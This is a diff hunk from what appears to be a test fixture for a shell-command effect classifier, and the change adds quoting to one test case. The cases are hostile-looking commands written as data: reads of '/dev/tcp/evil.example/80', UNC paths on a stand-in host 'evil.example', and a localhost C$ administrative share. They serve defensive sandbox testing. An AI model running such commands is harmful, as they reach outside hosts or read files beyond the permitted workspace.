@@ -424,7 +424,7 @@ posix effect=unknown | echo /dev/tcp/evil.example/80 | xargs cat
 posix@windows effect=unknown | cat //evil.example/share/x
 posix@windows effect=unknown | cat '\\\\evil.example\\share\\x'
 posix@windows effect=unknown | ls //evil.example/share
-posix@windows effect=unknown | cat //localhost/C$/Users/me/x
+posix@windows effect=unknown | cat '//localhost/C$/Users/me/x'
 posix@windows effect=reads_workspace | cat src/x
 posix effect=reads_beyond | cat //evil.example/share/x
 # The device's name hidden by quoting or an expansion.
